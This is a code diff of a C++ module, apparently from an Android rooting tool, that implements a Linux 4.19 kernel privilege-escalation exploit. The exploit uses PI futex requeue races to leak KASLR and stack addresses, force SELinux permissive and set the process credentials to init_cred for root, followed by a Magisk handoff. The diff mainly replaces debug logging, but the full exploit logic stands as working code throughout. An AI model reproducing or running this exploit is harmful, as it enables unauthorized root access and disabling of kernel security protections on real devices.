@@ -50,7 +50,6 @@
 #include <array>
 #include <pthread.h>
 #include <cerrno>
-#include <cstdarg>
 #include <cstdint>
 #include <cstdio>
 #include <cstring>
@@ -70,17 +69,6 @@ namespace lsprivilege::session::backend {
         constexpr int kT2TimeoutMs = 3000;
         constexpr int kCleanupTimeoutMs = 200;
 
-        /* Diagnostic: persist every legacy419 log line so a kernel panic
-         * cannot lose the last reached step in the page cache. */
-        void log_sync(const char *fmt, ...) {
-            va_list ap;
-            va_start(ap, fmt);
-            vprintf(fmt, ap);
-            va_end(ap);
-            fflush(stdout);
-            fsync(STDOUT_FILENO);
-        }
-
         struct Prec {
             uint64_t ip, sp, x8, x19, x20, x25;
         };
@@ -88,16 +76,14 @@ namespace lsprivilege::session::backend {
         struct Legacy419 {
             uint64_t text = 0, cur = 0;
             uint64_t init_task = 0, init_cred = 0, selinux_state = 0;
-            uint32_t task_cred = 0, task_real_cred = 0, task_prio = 0;
+            uint32_t task_cred = 0;
             int cpu_w = -1, cpu_h = -1;
             int sock = -1;
             int fs[8][6]{}; /* L, L2, M1, M2, Bf, K */
             int nfs = 0;
             /* stage state */
-            uint64_t stack_base = 0, fake_lock = 0, zero_val = 0, zero_tgt = 0;
+            uint64_t stack_base = 0, fake_lock = 0;
             uint64_t pc = 0, right = 0, lock = 0, task = 0;
-            volatile uint64_t dbg_pc = 0, dbg_right = 0, dbg_task = 0, dbg_lock = 0;
-            volatile uint32_t dbg_prio = 0;
             volatile int h_locked = 0, h_unlock = 0;
             volatile int t1_go = 0, t1_owns_l = 0, t1_blocked_m1 = 0, t1_done = 0, t1_ret = 0;
             volatile int t2_go = 0, t2_owns_m1 = 0, t2_done = 0, t2_ret = 0;
@@ -219,7 +205,7 @@ namespace lsprivilege::session::backend {
             }
             if (best < 8) return false;
             s.text = 0xffffff8008080000ULL + bs;
-            log_sync("[+] legacy419: kaslr text=%016llx votes=%d\n",
+            pr_success("legacy419: kaslr text=%016llx votes=%d\n",
                        (unsigned long long) s.text, best);
             return true;
         }
@@ -245,7 +231,7 @@ namespace lsprivilege::session::backend {
             }
             if (!bv || best < 3) return false;
             s.cur = bv;
-            log_sync("[+] legacy419: current=%016llx hits=%d\n", (unsigned long long) bv, best);
+            pr_success("legacy419: current=%016llx hits=%d\n", (unsigned long long) bv, best);
             return true;
         }
 
@@ -268,7 +254,7 @@ namespace lsprivilege::session::backend {
                 if (++bcnt[k] > best) { best = bcnt[k]; maj = b; }
             }
             s.stack_base = maj;
-            log_sync("legacy419: stack leak n=%d ok=%d votes=%d base=%016llx\n",
+            pr_info("legacy419: stack leak n=%d ok=%d votes=%d base=%016llx\n",
                     n, ok, best, (unsigned long long) maj);
         }
 
@@ -339,9 +325,6 @@ namespace lsprivilege::session::backend {
                 const uint64_t v_pc = s->pc, v_right = s->right;
                 const uint64_t v_task = s->task, v_lock = s->lock;
                 const uint32_t v_prio = 111;
-                s->dbg_pc = v_pc; s->dbg_right = v_right;
-                s->dbg_task = v_task; s->dbg_lock = v_lock;
-                s->dbg_prio = v_prio;
                 memcpy(buf + 8, &af, 2);
                 memcpy(buf + 0x88, &af, 2);
                 memcpy(buf + 0x78 + 0x00, &v_pc, 8);
@@ -379,7 +362,11 @@ namespace lsprivilege::session::backend {
                     /* No syscall here: sched_yield() would reuse this
                      * thread's kernel stack and overwrite the stamped waiter
                      * before the trigger consumes it. */
+#if defined(__aarch64__)
                     __asm__ volatile("yield" ::: "memory");
+#else
+                    __asm__ volatile("" ::: "memory");
+#endif
                 }
             }
         }
@@ -406,14 +393,14 @@ namespace lsprivilege::session::backend {
             const int idx = s.nfs - 1;
             int *f = s.fs[idx];
             if (!s.w_returned) return;
-            if (lock_pi(&f[5])) { log_sync("[-] legacy419: cleanup lock K failed\n"); return; }
+            if (lock_pi(&f[5])) { pr_warning("legacy419: cleanup lock K failed\n"); return; }
             int req = s.cl_done[idx] + 1;
             __sync_synchronize();
             s.cl_req[idx] = req;
             __sync_synchronize();
             for (int i = 0; i < 3000 && s.cl_done[idx] != req; i++) ms(1);
             unlock_pi(&f[5]);
-            log_sync("legacy419: cleanup req=%d done=%d ret=%d\n", req, s.cl_done[idx], s.cl_ret[idx]);
+            pr_info("legacy419: cleanup req=%d done=%d ret=%d\n", req, s.cl_done[idx], s.cl_ret[idx]);
         }
 
         bool run_stage(Legacy419 &s, uint64_t pc, uint64_t right) {
@@ -435,8 +422,8 @@ namespace lsprivilege::session::backend {
             pthread_t thW, thH, thT1, thT2, thHB;
             pthread_create(&thW, nullptr, w_thr, &s);
             for (int i = 0; i < 3000 && !s.stack_base; i++) ms(1);
-            if (!s.stack_base) { log_sync("[-] legacy419: stage W stack leak failed\n"); return false; }
-            log_sync("legacy419: stage stack=%016llx\n", (unsigned long long) s.stack_base);
+            if (!s.stack_base) { pr_warning("legacy419: stage W stack leak failed\n"); return false; }
+            pr_info("legacy419: stage stack=%016llx\n", (unsigned long long) s.stack_base);
             s.fake_lock = s.stack_base + 0x100;
             s.lock = s.fake_lock;
             pthread_create(&thH, nullptr, h_thr, &s);
@@ -454,38 +441,32 @@ namespace lsprivilege::session::backend {
             ms(250);
             s.w_queued = 1; __sync_synchronize(); ms(250);
             int r1 = cmp_requeue_pi(&f[1], &f[0]);
-            log_sync("legacy419: requeue1=%d t2_done_at_requeue=%d\n", r1, s.t2_done);
+            pr_info("legacy419: requeue1=%d t2_done_at_requeue=%d\n", r1, s.t2_done);
             if (r1 != -EDEADLK) { cleanup_stage(s); return false; }
             /* Wait for T2 timeout while W is still blocked in the wait. */
             for (int i = 0; i < kT2TimeoutMs + 3000 && !s.t2_done; i++) ms(1);
-            if (!s.t2_done) { log_sync("[-] legacy419: T2 timeout wait failed\n"); cleanup_stage(s); return false; }
-            log_sync("legacy419: t2 done\n");
+            if (!s.t2_done) { pr_warning("legacy419: T2 timeout wait failed\n"); cleanup_stage(s); return false; }
+            pr_info("legacy419: t2 done\n");
             f[0] = 0; __sync_synchronize();
             ms(50);
             (void) cmp_requeue_pi(&f[1], &f[0]);
             for (int i = 0; i < 3000 && !s.w_returned; i++) ms(1);
-            if (!s.w_returned) { log_sync("[-] legacy419: W did not return\n"); cleanup_stage(s); return false; }
-            log_sync("legacy419: w returned\n");
+            if (!s.w_returned) { pr_warning("legacy419: W did not return\n"); cleanup_stage(s); return false; }
+            pr_info("legacy419: w returned\n");
             s.stamp_go = 1; __sync_synchronize();
             for (int i = 0; i < 3000 && !s.w_stamped; i++) ms(1);
-            if (!s.w_stamped) { log_sync("[-] legacy419: W did not stamp\n"); cleanup_stage(s); return false; }
-            log_sync("legacy419: w stamped ret=%d pc=%016llx right=%016llx task=%016llx lock=%016llx\n",
+            if (!s.w_stamped) { pr_warning("legacy419: W did not stamp\n"); cleanup_stage(s); return false; }
+            pr_info("legacy419: w stamped ret=%d pc=%016llx right=%016llx task=%016llx lock=%016llx\n",
                     s.stamp_ret, (unsigned long long) s.pc, (unsigned long long) s.right,
                     (unsigned long long) s.task, (unsigned long long) s.lock);
-            log_sync("legacy419: w saw pc=%016llx right=%016llx task=%016llx lock=%016llx prio=%u t2_ret=%d w_ret=%d\n",
-                    (unsigned long long) s.dbg_pc, (unsigned long long) s.dbg_right,
-                    (unsigned long long) s.dbg_task, (unsigned long long) s.dbg_lock,
-                    (unsigned) s.dbg_prio, s.t2_ret, s.w_ret);
-            log_sync("legacy419: W triggered H_B (hb_go=%d hb_started=%d)\n",
-                    s.hb_go, s.hb_started);
             for (int i = 0; i < 3000 && !s.hb_started; i++) ms(1);
-            log_sync("legacy419: hb started=%d\n", s.hb_started);
+            pr_info("legacy419: hb started=%d\n", s.hb_started);
             ms(300);
-            log_sync("legacy419: post-trigger-300ms hb_done=%d\n", s.hb_done);
+            pr_info("legacy419: post-trigger-300ms hb_done=%d\n", s.hb_done);
             ms(1200);
-            log_sync("legacy419: hb done=%d ret=%d\n", s.hb_done, s.hb_ret);
+            pr_info("legacy419: hb done=%d ret=%d\n", s.hb_done, s.hb_ret);
             cleanup_stage(s);
-            log_sync("legacy419: stage returned\n");
+            pr_info("legacy419: stage returned\n");
             return true;
         }
     } // namespace
@@ -500,13 +481,14 @@ namespace lsprivilege::session::backend {
 
     StageResult run_legacy_419(ExploitSession &session, const profile::kernel_offsets &decoded,
                                const char *, bool) {
+        (void) session;
         /* run_setup() (which normally sets stdio unbuffered) is skipped for the
          * 4.19 dispatch; without this, a kernel panic loses the whole log. */
         setvbuf(stdout, nullptr, _IONBF, 0);
         setvbuf(stderr, nullptr, _IONBF, 0);
         signal(SIGPIPE, SIG_IGN);
         if (!legacy419_profile_supported(decoded)) {
-            pr_error("legacy419: unsupported profile (requires %s / kernel_major 4 / multicast_waiter)\n", kRelease);
+            pr_warning("legacy419: unsupported profile (requires %s / kernel_major 4 / multicast_waiter)\n", kRelease);
             return StageResult::Failed;
         }
         Legacy419 s{};
@@ -534,14 +516,12 @@ namespace lsprivilege::session::backend {
                               ? decoded.offsets.selinux_enforcing - 1
                               : decoded.offsets.selinux_enforcing;
         s.task_cred = decoded.task.cred;
-        s.task_real_cred = decoded.task.real_cred;
-        s.task_prio = decoded.task.prio;
         s.sock = static_cast<int>(socket(AF_INET, SOCK_DGRAM | SOCK_CLOEXEC, 0));
         if (s.sock < 0) return StageResult::Failed;
         if (!leak_slide(s) || !leak_current(s)) { close(s.sock); return StageResult::Failed; }
         s.task = s.text + s.init_task;
-        log_sync("legacy419: cpus W=%d H_B=%d\n", s.cpu_w, s.cpu_h);
-        log_sync("legacy419: text=%016llx current=%016llx init_task=%llx init_cred=%llx selinux=%llx task_cred=%x\n",
+        pr_info("legacy419: cpus W=%d H_B=%d\n", s.cpu_w, s.cpu_h);
+        pr_info("legacy419: text=%016llx current=%016llx init_task=%llx init_cred=%llx selinux=%llx task_cred=%x\n",
                 (unsigned long long) s.text, (unsigned long long) s.cur,
                 (unsigned long long) s.init_task, (unsigned long long) s.init_cred,
                 (unsigned long long) s.selinux_state, s.task_cred);
@@ -550,19 +530,19 @@ namespace lsprivilege::session::backend {
         for (int attempt = 0; attempt < 3 && !ok; attempt++) {
             const bool staged = run_stage(s, s.text + kInitStackOff, s.text + s.selinux_state);
             const int e = attack::check_selinux_off();
-            log_sync("legacy419: r1 attempt=%d staged=%d selinux_off=%d\n", attempt + 1, staged ? 1 : 0, e);
+            pr_info("legacy419: r1 attempt=%d staged=%d selinux_off=%d\n", attempt + 1, staged ? 1 : 0, e);
             if (staged && e) ok = true;
         }
-        if (!ok) { pr_error("legacy419: r1 failed\n"); close(s.sock); return StageResult::Failed; }
-        log_sync("[+] legacy419: r1-verified (SELinux permissive)\n");
+        if (!ok) { pr_warning("legacy419: r1 failed\n"); close(s.sock); return StageResult::Failed; }
+        pr_success("legacy419: r1-verified (SELinux permissive)\n");
         /* r2: current->cred = &init_cred */
         ok = false;
         for (int attempt = 0; attempt < 3 && !ok; attempt++) {
             if (!run_stage(s, s.text + s.init_cred, s.cur + s.task_cred)) break;
             if (geteuid() == 0) ok = true;
         }
-        if (!ok) { pr_error("legacy419: r2 failed\n"); close(s.sock); return StageResult::Failed; }
-        log_sync("[+] legacy419: r2-verified (euid=0)\n");
+        if (!ok) { pr_warning("legacy419: r2 failed\n"); close(s.sock); return StageResult::Failed; }
+        pr_success("legacy419: r2-verified (euid=0)\n");
         close(s.sock);
         /* Userspace Magisk handoff: CONFIG_MODULE_SIG_FORCE=y blocks unsigned
          * .ko late-load, so the temporary root manager is started by the
@@ -585,12 +565,12 @@ namespace lsprivilege::session::backend {
                 _exit(127);
             }
             if (pid > 0) {
-                log_sync("[+] legacy419: Magisk userspace handoff started pid=%d\n", static_cast<int>(pid));
+                pr_success("legacy419: Magisk userspace handoff started pid=%d\n", static_cast<int>(pid));
             } else {
-                log_sync("[-] legacy419: Magisk handoff fork failed errno=%d\n", errno);
+                pr_warning("legacy419: Magisk handoff fork failed errno=%d\n", errno);
             }
         } else {
-            log_sync("[-] legacy419: %s not staged; temporary root only\n", magisk_setup);
+            pr_warning("legacy419: %s not staged; temporary root only\n", magisk_setup);
         }
         return StageResult::Done;
     }
